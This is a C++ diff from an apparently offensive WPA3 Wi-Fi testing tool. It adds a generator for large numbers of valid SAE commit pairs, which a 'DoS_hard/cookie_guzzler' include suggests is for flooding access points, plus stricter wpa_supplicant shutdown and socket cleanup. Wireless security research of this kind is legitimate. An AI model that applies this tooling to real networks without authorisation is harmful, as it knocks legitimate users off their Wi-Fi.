@@ -5,6 +5,7 @@
 #include <openssl/ec.h>
 #include <openssl/obj_mac.h>
 #include <sys/socket.h>
+#include <thread>
 #include <unistd.h>
 #include <unordered_map>
 #include "attacks/DoS_hard/cookie_guzzler/cookie_guzzler.h"
@@ -55,9 +56,25 @@ optional<sae_helper::SAEPair> capture_sae_commit(
 static void kill_wpa_supplicant_daemon(const string &pid_file) {
 	ifstream f(pid_file);
 	pid_t pid = 0;
-	if(f >> pid && pid > 0) {
-		kill(pid, SIGTERM);
-		log(LogLevel::DEBUG, "Sent SIGTERM to wpa_supplicant daemon PID {}", pid);
+	if(!(f >> pid) || pid <= 0) { return; }
+	kill(pid, SIGTERM);
+	log(LogLevel::DEBUG, "Sent SIGTERM to wpa_supplicant daemon PID {}", pid);
+	const auto wait_exit = [&](const milliseconds timeout) {
+		const auto deadline = steady_clock::now() + timeout;
+		while(steady_clock::now() < deadline) {
+			if(kill(pid, 0) == -1) { return true; }
+			this_thread::sleep_for(milliseconds(10));
+		}
+		return kill(pid, 0) == -1;
+	};
+	if(wait_exit(milliseconds(3000))) {
+		log(LogLevel::DEBUG, "wpa_supplicant daemon PID {} exited", pid);
+		return;
+	}
+	log(LogLevel::WARNING, "wpa_supplicant daemon PID {} did not exit after SIGTERM, sending SIGKILL", pid);
+	kill(pid, SIGKILL);
+	if(!wait_exit(milliseconds(1000))) {
+		log(LogLevel::WARNING, "wpa_supplicant daemon PID {} still present after SIGKILL", pid);
 	}
 }
 
@@ -106,6 +123,8 @@ optional<sae_helper::SAEPair> get_commit_values(RunStatus &rs, const string &ifa
 	if(filesystem::exists(pid_file)) { kill_wpa_supplicant_daemon(pid_file); }
 	filesystem::remove(pid_file);
 	filesystem::remove(conf_path);
+	const string socket = "/var/run/wpa_supplicant/" + iface;
+	if(filesystem::exists(socket)) { filesystem::remove(socket); }
 	return sae_params;
 }
 
@@ -130,6 +149,44 @@ sae_helper::SAEPair make_probe_pair(const sae_defs::SaeGroup gid) {
 	BN_free(y);
 	EC_GROUP_free(grp);
 	return p;
+}
+
+vector<sae_helper::SAEPair> make_sae_commit_pairs(const sae_defs::SaeGroup gid, const size_t count) {
+	static const map<sae_defs::SaeGroup, int> nids = { { sae_defs::SaeGroup::P256, NID_X9_62_prime256v1 },
+		{ sae_defs::SaeGroup::P384, NID_secp384r1 },
+		{ sae_defs::SaeGroup::P521, NID_secp521r1 } };
+	unique_ptr<EC_GROUP, decltype(&EC_GROUP_free)> grp(EC_GROUP_new_by_curve_name(nids.at(gid)), EC_GROUP_free);
+	if(!grp) { throw run_err("EC_GROUP_new_by_curve_name failed"); }
+	const size_t len = (EC_GROUP_get_degree(grp.get()) + 7) / 8;
+	unique_ptr<BIGNUM, decltype(&BN_free)> order(BN_new(), BN_free);
+	unique_ptr<BIGNUM, decltype(&BN_free)> scalar(BN_new(), BN_free);
+	unique_ptr<BIGNUM, decltype(&BN_free)> x(BN_new(), BN_free);
+	unique_ptr<BIGNUM, decltype(&BN_free)> y(BN_new(), BN_free);
+	unique_ptr<EC_POINT, decltype(&EC_POINT_free)> point(EC_POINT_new(grp.get()), EC_POINT_free);
+	if(!order || !scalar || !x || !y || !point || !EC_GROUP_get_order(grp.get(), order.get(), nullptr)) {
+		throw run_err("Failed to initialize SAE commit pair generator");
+	}
+	vector<sae_helper::SAEPair> pairs;
+	pairs.reserve(count);
+	for(size_t i = 0; i < count; ++i) {
+		// Hostapd requires 1 < scalar < order.
+		do {
+			if(!BN_rand_range(scalar.get(), order.get())) { throw run_err("BN_rand_range failed"); }
+		} while(BN_is_zero(scalar.get()) || BN_is_one(scalar.get()));
+		if(!EC_POINT_mul(grp.get(), point.get(), nullptr, EC_GROUP_get0_generator(grp.get()), scalar.get(), nullptr) ||
+			!EC_POINT_get_affine_coordinates(grp.get(), point.get(), x.get(), y.get(), nullptr)) {
+			throw run_err("Failed to derive SAE commit element");
+		}
+		sae_helper::SAEPair p;
+		p.group_id = gid;
+		p.scalar.resize(len);
+		BN_bn2binpad(scalar.get(), p.scalar.data(), static_cast<int>(len));
+		p.element.resize(len * 2);
+		BN_bn2binpad(x.get(), p.element.data(), static_cast<int>(len));
+		BN_bn2binpad(y.get(), p.element.data() + len, static_cast<int>(len));
+		pairs.push_back(std::move(p));
+	}
+	return pairs;
 }
 
 static unordered_map<uint16_t, sae_helper::SAEPair> probe_supported_groups(
